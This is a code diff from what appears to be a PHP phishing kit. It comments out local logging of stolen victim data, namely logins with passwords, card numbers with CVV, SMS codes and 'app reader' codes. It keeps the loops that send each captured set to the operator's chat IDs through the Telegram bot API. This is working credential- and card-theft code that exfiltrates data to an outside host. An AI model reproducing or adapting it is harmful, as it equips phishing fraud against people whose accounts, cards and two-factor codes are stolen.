@@ -47,10 +47,10 @@ Panel Link : $panel_link
 ");
 
 
-$oldlogs = $m->getData()["LOGS"];
-$newlogs = $oldlogs."\n+ LOGIN [ $login | $password ] ";
-$arr = array("LOGS"=>$newlogs);
-$m->update($arr);
+//$oldlogs = $m->getData()["LOGS"];
+//$newlogs = $oldlogs."\n+ LOGIN [ $login | $password ] ";
+//$arr = array("LOGS"=>$newlogs);
+//$m->update($arr);
 
 foreach($ids as $id){
 $url = "https://api.telegram.org/bot$bot/sendMessage?chat_id=$id&text=$telegram_content";
@@ -79,10 +79,10 @@ Panel Link : $panel_link
 ");
 
 
-$oldlogs = $m->getData()["LOGS"];
-$newlogs = $oldlogs."\n+ CC [ $login | $password | $cvv ] ";
-$arr = array("LOGS"=>$newlogs);
-$m->update($arr);
+//$oldlogs = $m->getData()["LOGS"];
+//$newlogs = $oldlogs."\n+ CC [ $login | $password | $cvv ] ";
+//$arr = array("LOGS"=>$newlogs);
+//$m->update($arr);
 
 
 foreach($ids as $id){
@@ -105,10 +105,10 @@ $telegram_content = urlencode("
 Panel Link : $panel_link 
 ");
 
-$oldlogs = $m->getData()["LOGS"];
-$newlogs = $oldlogs."\n+ SMS [ $sms ] ";
-$arr = array("LOGS"=>$newlogs);
-$m->update($arr);
+//$oldlogs = $m->getData()["LOGS"];
+//$newlogs = $oldlogs."\n+ SMS [ $sms ] ";
+//$arr = array("LOGS"=>$newlogs);
+//$m->update($arr);
 
 foreach($ids as $id){
 $url = "https://api.telegram.org/bot$bot/sendMessage?chat_id=$id&text=$telegram_content";
@@ -127,10 +127,10 @@ $telegram_content = urlencode("
 Panel Link : $panel_link 
 ");
 
-$oldlogs = $m->getData()["LOGS"];
-$newlogs = $oldlogs."\n+ APP READER [ $sms ] ";
-$arr = array("LOGS"=>$newlogs);
-$m->update($arr);
+//$oldlogs = $m->getData()["LOGS"];
+//$newlogs = $oldlogs."\n+ APP READER [ $sms ] ";
+//$arr = array("LOGS"=>$newlogs);
+//$m->update($arr);
 foreach($ids as $id){
 $url = "https://api.telegram.org/bot$bot/sendMessage?chat_id=$id&text=$telegram_content";
 sendBot($url);
